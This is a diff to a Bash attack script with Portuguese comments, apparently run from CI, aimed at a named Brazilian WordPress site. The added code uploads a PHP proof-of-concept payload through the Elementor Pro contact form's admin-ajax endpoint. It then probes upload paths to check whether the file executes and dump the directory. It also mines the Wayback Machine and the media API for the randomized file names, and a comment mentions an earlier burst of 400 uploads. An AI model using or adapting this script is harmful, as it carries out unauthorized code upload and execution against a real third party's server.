@@ -65,6 +65,8 @@ if jqok '.routes' "$LAST"; then
   grep -i 'form' "$OUT/routes.match" | tee -a "$LOG" || true
   say "-- refs 'forms/' cru no indice wp-json:"
   grep -oiE "[^\"' <>]*forms/[^\"' <>]*" "$LAST" 2>/dev/null | sort -u | head -15 | tee -a "$LOG" || true
+  say "-- rotas 'document' no indice:"
+  grep -i 'document' "$OUT/routes.all" 2>/dev/null | head -20 | tee -a "$LOG" || true
 else
   say "-- wp-json NAO retornou JSON de rotas (jschallenge/WAF?)"
 fi
@@ -166,7 +168,7 @@ head -c 300 "$LAST" 2>/dev/null | tr '\n' ' ' | tee -a "$LOG"; echo
 
 # ---------- 9) nomes citados em runs anteriores do rvg-sweep (log via API) ----------
 if [[ -n "${GITHUB_TOKEN:-}" && -n "${GITHUB_REPOSITORY:-}" ]]; then
-  gh(){ curl -s --max-time 20 -H "Authorization: Bearer $GITHUB_TOKEN" -H "Accept: application/vnd.github+json" "$1" 2>/dev/null; }
+  gh(){ curl -sL --max-time 20 -H "Authorization: Bearer $GITHUB_TOKEN" -H "Accept: application/vnd.github+json" "$1" 2>/dev/null; }
   srun="$(gh "$GITHUB_API_URL/repos/$GITHUB_REPOSITORY/actions/workflows/rvg-sweep.yml/runs?per_page=3" | jq -r '.workflow_runs[0].id // empty' 2>/dev/null)"
   if [[ -n "$srun" ]]; then
     sjid="$(gh "$GITHUB_API_URL/repos/$GITHUB_REPOSITORY/actions/runs/$srun/jobs" | jq -r '.jobs[0].id // empty' 2>/dev/null)"
@@ -179,12 +181,57 @@ if [[ -n "${GITHUB_TOKEN:-}" && -n "${GITHUB_REPOSITORY:-}" ]]; then
   fi
 fi
 
+# ---------- 10) o poc.php do burst? (400 uploads ja existem do run anterior) ----------
+poc_names(){ # $1=bodyfile $2=label -> extrai nomes do scandir-dump se RVG-POC aparecer
+  if grep -q 'RVG-POC' "$1" 2>/dev/null; then
+    grep -oE '[0-9a-f]{8,16}\.php' "$1" | sort -u > "$OUT/poc.$2.names"
+    say "-- [$2] POC VIVO! scandir-dump com $(wc -l < "$OUT/poc.$2.names" | tr -d ' ') nomes"
+    head -25 "$OUT/poc.$2.names" | tee -a "$LOG" || true
+  fi
+}
+probe "poc-slash" "$FORMS"'poc.php/'
+poc_names "$LAST" "slash"
+probe "poc-space-slash" "$FORMS"'poc.php%20/'
+poc_names "$LAST" "space"
+probe "formfiles-poc" "$BASE/wp-content/uploads/elementor/form_files/poc.php/"
+poc_names "$LAST" "ff"
+probe "media-search-poc" "$BASE/wp-json/wp/v2/media?per_page=100&search=poc"
+media_report "media-search-poc"
+
+# POST unico no AJAX c/ payload -> dump da resposta (o burst anterior devolveu 195B)
+if cat > "$OUT/payload.php" <<'PEOF'
+<?php
+echo "RVG-POC | round3\n";
+$files = array_values(array_diff(scandir(__DIR__), ['.', '..']));
+echo "scandir(".count($files)."):\n";
+foreach ($files as $f) { echo "  ".$f."\n"; }
+PEOF
+then
+  acode="$(curl -s --max-time 60 -A "$UA" -o "$OUT/ajax_resp.txt" -w '%{http_code} %{size_download}' -X POST "$BASE/wp-admin/admin-ajax.php" \
+    -F action=elementor_pro_forms_send_form -F post_id=47 -F form_id=29ea748 -F queried_id=47 \
+    -F "referer_title=Contato - Rota Verde Goias" \
+    -F "form_fields[name]=Round3" -F "form_fields[email]=r3@example.com" \
+    -F "form_fields[message]=Round3 probe." \
+    -F "form_fields[assunto_ouvidoria]=Elogio" -F "form_fields[tipo_pessoa]=Pessoa fisica" \
+    -F "form_fields[field_1c798fe]=12.345.678/0001-90" -F "form_fields[field_9860879]=12.345.678/0001-90" \
+    -F "form_fields[field_15bd7d3]=(62)99999-9999" \
+    -F "form_fields[field_57eeea8][]=@$OUT/payload.php;filename=poc.php" 2>/dev/null)" || acode="ERR"
+  say "== [AJAX-POST] admin-ajax.php elementor_pro_forms_send_form => $acode"
+  head -c 600 "$OUT/ajax_resp.txt" 2>/dev/null | tr '\n' ' ' | tee -a "$LOG"; echo
+  grep -oE '[0-9a-f]{8,16}\.php' "$OUT/ajax_resp.txt" 2>/dev/null | sort -u | head -20 | tee -a "$LOG" || true
+  grep -oiE "[^\"' <>]*\.php[^\"' <>]*" "$OUT/ajax_resp.txt" 2>/dev/null | sort -u | head -10 | tee -a "$LOG" || true
+fi
+
+# Wayback CDX (bonus - host externo, de graca)
+probe "wayback-cdx" "https://web.archive.org/cdx/search/cdx?url=rotaverdegoias.com.br/wp-content/uploads/elementor/forms/*&fl=original&collapse=urlkey&limit=80"
+grep -oE '[0-9a-f]{8,16}\.php' "$LAST" 2>/dev/null | sort -u > "$OUT/wayback.forms" || true
+
 # ---------- VEREDITO ----------
 say ""
 say "########## VEREDITO ##########"
 say "-- requests totais: $N"
 FOUND=0
-for f in "$OUT"/forms.*.txt "$OUT"/forms.*.tsv "$OUT"/autoindex*.hrefs "$OUT"/sitemap.forms "$OUT"/rendered.forms "$OUT"/sweeplog.forms; do
+for f in "$OUT"/forms.*.txt "$OUT"/forms.*.tsv "$OUT"/autoindex*.hrefs "$OUT"/sitemap.forms "$OUT"/rendered.forms "$OUT"/sweeplog.forms "$OUT"/poc.*.names "$OUT"/wayback.forms; do
   [[ -s "$f" ]] || continue
   cnt="$(wc -l < "$f" | tr -d ' ')"
   say "-- FONTE $(basename "$f"): $cnt nome(s)"
@@ -194,7 +241,7 @@ done
 if (( FOUND > 0 )); then
   say "-- VEREDITO: SIM — existe rota que revela nomes de forms/*.php (fontes acima)"
   say "-- nomes uniqid candidatos (todas as fontes, ate 20):"
-  cat "$OUT"/forms.*.txt "$OUT"/forms.*.tsv "$OUT"/autoindex*.hrefs "$OUT"/sitemap.forms "$OUT"/rendered.forms "$OUT"/sweeplog.forms 2>/dev/null \
+  cat "$OUT"/forms.*.txt "$OUT"/forms.*.tsv "$OUT"/autoindex*.hrefs "$OUT"/sitemap.forms "$OUT"/rendered.forms "$OUT"/sweeplog.forms "$OUT"/poc.*.names "$OUT"/wayback.forms 2>/dev/null \
     | sed 's/.*\///' | grep -oE '[0-9a-f]{6,16}\.php' | sort -u | head -20 | tee -a "$LOG" || true
 else
   say "-- VEREDITO: NAO — nenhuma rota revelou nomes; varredura aleatoria segue o caminho"
